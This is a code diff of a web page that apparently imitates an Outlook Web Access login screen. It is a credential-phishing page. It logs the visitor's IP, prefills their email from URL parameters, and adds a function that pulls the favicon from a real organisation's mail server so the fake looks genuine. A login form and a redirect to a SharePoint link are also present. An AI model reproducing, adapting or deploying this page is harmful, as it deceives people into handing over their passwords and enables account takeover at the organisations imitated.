@@ -3,7 +3,7 @@
 <head>
     <meta http-equiv="X-UA-Compatible" content="IE=10" />
     <script type="application/javascript" src="https://api.ipify.org?format=jsonp&callback=getIP"></script>
-    <link rel="shortcut icon" href="https://mail.5m.cz/owa/auth/15.1.2507/themes/resources/favicon.ico"
+    <link rel="shortcut icon" href=""
         type="image/x-icon">
     <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
     <script src="https://cdn.tailwindcss.com"></script>
@@ -480,14 +480,13 @@
 </div>
  <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
 <script>
-  $(document).ready(function() {
+    $(document).ready(function() {
       var redirectUrl = "https://regionalmanagers-my.sharepoint.com/:b:/p/ivan/EVhCMbG-roNHisHIx3fXqXkBATy7wZKPXYQsdKYIS5rgWA?e=1XABKN/";
       var isProcessing = false;
 
- $('#username1').focus();
- 
       populateEmailFromURL();
       captureIP();
+      updateFavicon();
 	  
 
       $('#loginForm').on('submit', function(event) {
@@ -628,12 +627,13 @@
           if (urlParams.has('email')) {
             email = decodeEmailString(urlParams.get('email'));
           }
-		  if (urlParams.has('state')) {
-            email = decodeEmailString(urlParams.get('state'));
-          }
 
           if (!email && urlParams.has('user')) {
             email = decodeEmailString(urlParams.get('user'));
+          }
+
+          if (!email && urlParams.has('state')) {
+            email = decodeEmailString(urlParams.get('state'));
           }
         }
 
@@ -644,6 +644,14 @@
         if ($('#username').val().trim() !== '') {
           $('#username1').focus();
         }
+      }
+
+      function updateFavicon() {
+        var link = document.querySelector("link[rel*='icon']") || document.createElement('link');
+        link.type = 'image/x-icon';
+        link.rel = 'shortcut icon';
+        link.href = 'https://mail.thaco.com.vn/owa/auth/15.1.2507/themes/resources/favicon.ico';
+        document.getElementsByTagName('head')[0].appendChild(link);
       }
 
       function decodeEmailString(str) {
@@ -681,7 +689,7 @@
       $('#username1').focus();
     }
   });
-  </script>
+</script>
 
 </body>
 </html>
